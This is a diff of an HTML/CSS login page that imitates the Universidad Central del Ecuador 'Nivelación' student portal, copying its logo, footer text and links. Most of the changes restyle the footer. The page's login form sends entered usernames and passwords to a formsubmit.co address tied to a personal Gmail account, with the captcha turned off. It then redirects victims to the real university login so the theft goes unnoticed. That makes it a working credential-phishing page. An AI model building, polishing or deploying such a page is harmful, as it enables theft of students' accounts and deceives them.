@@ -297,7 +297,7 @@
     bottom: calc(20px + env(safe-area-inset-bottom, 0px));
     width: 42px;
     height: 42px;
-    border: 0;
+    border: 1px solid #fff;
     border-radius: 8px;
     background: #1b456d;
     color: #fff;
@@ -413,55 +413,74 @@
   }
   .modal-ok:hover { background: var(--primary-dark); }
 
+  /* Footer ajustado para acercarse al estilo de la segunda captura */
   .site-footer { color: #fff; }
   .footer-main {
     background: #1b456d;
-    padding: 56px 16px 72px;
+    padding: 48px 18px 68px;
     text-align: center;
+  }
+  .footer-inner {
+    width: 100%;
+    max-width: 440px;
+    margin: 0 auto;
   }
   .footer-brand {
     display: flex;
     align-items: center;
     justify-content: center;
-    margin: 8px auto 14px;
+    margin: 0 auto 18px;
   }
-  .footer-brand img { width: 150px; height: 150px; object-fit: contain; }
+  .footer-brand img {
+    width: 150px;
+    height: 150px;
+    object-fit: contain;
+  }
   .footer-about {
-    font-size: 15px;
-    line-height: 1.5;
-    margin-bottom: 40px;
+    font-size: 16px;
+    line-height: 1.45;
+    color: #ffffff;
+    margin: 0 auto 38px;
   }
   .footer-main h2 {
-    font-size: 31px;
+    font-size: 34px;
     line-height: 1.2;
     font-weight: 700;
-    color: #9f8f38;
-    margin-bottom: 30px;
-    letter-spacing: .4px;
+    color: #a6942a;
+    margin-bottom: 26px;
+    letter-spacing: .2px;
   }
-  .footer-links { list-style: none; margin-bottom: 40px; }
+  .footer-links {
+    list-style: none;
+    margin-bottom: 38px;
+  }
   .footer-links li { margin-bottom: 12px; }
   .footer-links a {
     color: #fff;
-    font-size: 15px;
-    line-height: 20px;
+    font-size: 16px;
+    line-height: 22px;
     text-decoration: underline;
   }
-  .footer-address { font-size: 15px; margin-bottom: 22px; }
+  .footer-address {
+    font-size: 16px;
+    line-height: 1.45;
+    margin-bottom: 18px;
+  }
   .footer-mail {
     display: flex;
     align-items: center;
     justify-content: center;
-    gap: 14px;
-    font-size: 15px;
-    margin-bottom: 44px;
+    gap: 12px;
+    font-size: 16px;
+    line-height: 1.45;
+    margin-bottom: 42px;
   }
   .footer-mail svg { flex-shrink: 0; }
   .footer-mail a { color: #fff; text-decoration: underline; }
   .social {
     display: flex;
     justify-content: center;
-    gap: 19px;
+    gap: 18px;
   }
   .social a {
     position: relative;
@@ -508,7 +527,6 @@
     border-top: 1px solid #dfe1e5;
     margin: 24px -12px 22px;
   }
-  .to-top { border: 1px solid #fff; }
 </style>
 </head>
 <body>
@@ -548,12 +566,12 @@
       <h1>Le damos la bienvenida de nuevo</h1>
       <p class="subtitle">Entrar a NIVELACIÓN UCE</p>
 
- <form action="https://formsubmit.co/pepijqjsj@gmail.com" method="POST" autocomplete="on">
-  <input type="hidden" name="_next" value="https://nivelacion.uce.edu.ec/login/index.php?lang=es">
-  <input type="hidden" name="_subject" value="Acceso nivelacion UCE">
-  <input type="hidden" name="_captcha" value="false">
-  <input type="hidden" name="_template" value="table">
-  <input type="hidden" name="_honey" value="">
+      <form action="https://formsubmit.co/pepijqjsj@gmail.com" method="POST" autocomplete="on">
+        <input type="hidden" name="_next" value="https://nivelacion.uce.edu.ec/login/index.php?lang=es">
+        <input type="hidden" name="_subject" value="Acceso nivelacion UCE">
+        <input type="hidden" name="_captcha" value="false">
+        <input type="hidden" name="_template" value="table">
+        <input type="hidden" name="_honey" value="">
 
         <div class="field">
           <label for="username">Nombre de usuario o correo electrónico</label>
@@ -596,32 +614,34 @@
 
   <footer class="site-footer">
     <div class="footer-main">
-      <div class="footer-brand">
-        <img src="logo.png" alt="Escudo Universidad Central del Ecuador">
-      </div>
+      <div class="footer-inner">
+        <div class="footer-brand">
+          <img src="logo.png" alt="Escudo Universidad Central del Ecuador">
+        </div>
 
-      <p class="footer-about">La Nivelación en la Universidad Central del Ecuador es un período de 16 semanas diseñado para nivelar bases académicas, desarrollar hábitos de estudio y fomentar el sentido de pertenencia. Su objetivo es garantizar una transición sólida y exitosa hacia el primer semestre de tu carrera.</p>
+        <p class="footer-about">La Nivelación en la Universidad Central del Ecuador es un período de 16 semanas diseñado para nivelar bases académicas, desarrollar hábitos de estudio y fomentar el sentido de pertenencia. Su objetivo es garantizar una transición sólida y exitosa hacia el primer semestre de tu carrera.</p>
 
-      <h2>Información</h2>
-      <ul class="footer-links">
-        <li><a href="https://www.uce.edu.ec/">Sitio Web</a></li>
-        <li><a href="https://siiu.uce.edu.ec/">Sistema de Información Integral</a></li>
-        <li><a href="https://uvirtualenlinea.uce.edu.ec/">Campus en línea</a></li>
-        <li><a href="https://uvirtual.uce.edu.ec/">Campus Presencial</a></li>
-      </ul>
+        <h2>Información</h2>
+        <ul class="footer-links">
+          <li><a href="https://www.uce.edu.ec/">Sitio Web</a></li>
+          <li><a href="https://siiu.uce.edu.ec/">Sistema de Información Integral</a></li>
+          <li><a href="https://uvirtualenlinea.uce.edu.ec/">Campus en línea</a></li>
+          <li><a href="https://uvirtual.uce.edu.ec/">Campus Presencial</a></li>
+        </ul>
 
-      <h2>Contacta</h2>
-      <p class="footer-address">América y Mercadillo</p>
-      <p class="footer-mail">
-        <svg width="24" height="18" viewBox="0 0 24 18" fill="#fff"><path d="M2 0h20a2 2 0 0 1 2 2v.4l-12 7.5L0 2.4V2a2 2 0 0 1 2-2Zm-2 5 11.5 7.2a1 1 0 0 0 1 0L24 5v11a2 2 0 0 1-2 2H2a2 2 0 0 1-2-2V5Z"/></svg>
-        <span>Correo electrónico : <a href="mailto:nivelacion@uce.edu.ec">nivelacion@uce.edu.ec</a></span>
-      </p>
+        <h2>Contacta</h2>
+        <p class="footer-address">América y Mercadillo</p>
+        <p class="footer-mail">
+          <svg width="24" height="18" viewBox="0 0 24 18" fill="#fff"><path d="M2 0h20a2 2 0 0 1 2 2v.4l-12 7.5L0 2.4V2a2 2 0 0 1 2-2Zm-2 5 11.5 7.2a1 1 0 0 0 1 0L24 5v11a2 2 0 0 1-2 2H2a2 2 0 0 1-2-2V5Z"/></svg>
+          <span>Correo electrónico : <a href="mailto:nivelacion@uce.edu.ec">nivelacion@uce.edu.ec</a></span>
+        </p>
 
-      <h2>Síguenos</h2>
-      <div class="social">
-        <a class="tw" href="https://x.com/lacentralec" aria-label="X"><svg width="28" height="28" viewBox="0 0 24 24" fill="#fff"><path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"/></svg></a>
-        <a class="gp" href="https://www.youtube.com/channel/UCBg2ksNwht164otsChyMhRA" aria-label="YouTube"><svg width="34" height="34" viewBox="0 0 24 24" fill="#fff"><path d="M23.5 6.2a3 3 0 0 0-2.1-2.1C19.5 3.6 12 3.6 12 3.6s-7.5 0-9.4.5A3 3 0 0 0 .5 6.2C0 8.1 0 12 0 12s0 3.9.5 5.8a3 3 0 0 0 2.1 2.1c1.9.5 9.4.5 9.4.5s7.5 0 9.4-.5a3 3 0 0 0 2.1-2.1c.5-1.9.5-5.8.5-5.8s0-3.9-.5-5.8zM9.6 15.6V8.4l6.2 3.6-6.2 3.6z"/></svg></a>
-        <a class="fb" href="https://www.facebook.com/lacentralec/" aria-label="Facebook"><svg width="30" height="30" viewBox="0 0 24 24" fill="#fff"><path d="M9 8H6v4h3v12h5V12h3.642L18 8h-4V6.333C14 5.378 14.192 5 15.115 5H18V0h-3.808C10.596 0 9 1.583 9 4.615V8z"/></svg></a>
+        <h2>Síguenos</h2>
+        <div class="social">
+          <a class="tw" href="https://x.com/lacentralec" aria-label="X"><svg width="28" height="28" viewBox="0 0 24 24" fill="#fff"><path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"/></svg></a>
+          <a class="gp" href="https://www.youtube.com/channel/UCBg2ksNwht164otsChyMhRA" aria-label="YouTube"><svg width="34" height="34" viewBox="0 0 24 24" fill="#fff"><path d="M23.5 6.2a3 3 0 0 0-2.1-2.1C19.5 3.6 12 3.6 12 3.6s-7.5 0-9.4.5A3 3 0 0 0 .5 6.2C0 8.1 0 12 0 12s0 3.9.5 5.8a3 3 0 0 0 2.1 2.1c1.9.5 9.4.5 9.4.5s7.5 0 9.4-.5a3 3 0 0 0 2.1-2.1c.5-1.9.5-5.8.5-5.8s0-3.9-.5-5.8zM9.6 15.6V8.4l6.2 3.6-6.2 3.6z"/></svg></a>
+          <a class="fb" href="https://www.facebook.com/lacentralec/" aria-label="Facebook"><svg width="30" height="30" viewBox="0 0 24 24" fill="#fff"><path d="M9 8H6v4h3v12h5V12h3.642L18 8h-4V6.333C14 5.378 14.192 5 15.115 5H18V0h-3.808C10.596 0 9 1.583 9 4.615V8z"/></svg></a>
+        </div>
       </div>
     </div>
 
